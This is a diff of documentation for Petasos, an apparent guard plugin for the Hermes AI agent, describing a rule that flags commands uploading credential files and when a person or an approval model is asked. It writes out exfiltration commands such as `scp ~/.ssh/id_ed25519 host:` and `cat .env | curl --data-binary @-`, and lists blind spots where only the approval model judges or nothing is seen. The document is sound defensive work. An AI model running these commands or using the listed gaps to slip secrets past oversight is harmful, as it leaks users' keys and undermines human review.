@@ -297,24 +297,29 @@ Found by an outside review of the redesign before release.
   credential file to another machine, as in `scp ~/.ssh/id_ed25519 host:` or
   `scp .env host:`. It knows a file by its name, its folder or where a link
   leads, and opens none. A `cert.pem` that holds a private key goes through,
-  and so does a key under a name of your own. The programs it knows are `curl`,
-  `wget`, `scp`, `rsync`, `nc`, cloud storage tools and others. It follows the
-  file through pipes, variables and a copy made in the same command. The
-  question names up to eight files for each program. An answer to it covers
-  that one call, also when it is given for the session, and the question adds
-  no risk. A job that blocks risky commands, such as research, blocks the
-  command, and so does any job when nobody can be asked. When Hermes itself
-  puts the command to a person or to its approval model, Petasos leaves it to
-  Hermes. For Hermes's own `.env` Petasos asks a person itself when only the
-  approval model would judge the command, but only in some forms: `curl -T`,
-  `wget --post-file`, and a file handed over with `<`, which Petasos asks about
-  whoever judges it. Other forms, such as `curl -d @.env` or `cat .env | curl
-  --data-binary @-`, are left to the approval model. Petasos does not see a
-  file that an earlier call copied to another name, what is in a script file,
-  or a program that opens its own connection, as Python's `requests` does. The
-  [scanner reference](docs/reference/scanners.md) lists the programs and the
-  names. The rule is `petasos.syntactic.command.credential-upload`, and
-  `rules.suppress` turns it off.
+  and so does a key under a name of your own. The programs it knows are
+  `curl`, `wget`, `scp`, `rsync`, `nc`, cloud storage tools and others. It
+  follows the file through pipes, variables and a copy made in the same
+  command. The question names up to eight files for each program. An answer to
+  it covers that one call, also when it is given for the session, and the
+  question adds no risk. A job that blocks risky commands, such as research,
+  blocks the command, and so does any job when nobody can be asked. When
+  Hermes itself puts the command to a person or to its approval model, Petasos
+  leaves it to Hermes, also once the conversation looks risky. The approval
+  model can then let a key file go without asking anyone. Hermes's own `.env`
+  is covered in part. Petasos asks a person about it itself when the command
+  is `curl -T` or `wget --post-file`, or hands the file over with `<`. In most
+  other forms it leaves Hermes's own `.env` to the approval model as well. On
+  Hermes 1.0.7 that model alone judged `curl -d @.env`, `curl -F f=@.env`,
+  `cat .env | curl --data-binary @-` and `curl -d "$(cat .env)"`. That version
+  does not flag a plain `scp`, `rsync` or `nc`, so Petasos asks about those.
+  With Hermes's `approvals.mode` set to `manual`, a person is asked about all
+  of them. Petasos does not see a file that an earlier call copied to another
+  name, what is in a script file, or a program that opens its own connection,
+  as Python's `requests` does. The [scanner
+  reference](docs/reference/scanners.md) lists the programs and the names. The
+  rule is `petasos.syntactic.command.credential-upload`, and `rules.suppress`
+  turns it off.
 - The guard reads what one call of `process_manage` types into a running
   process as it reads a terminal command, so `hermes plugins disable petasos`
   typed into a background shell asks. It cannot know the folder there, so `rm
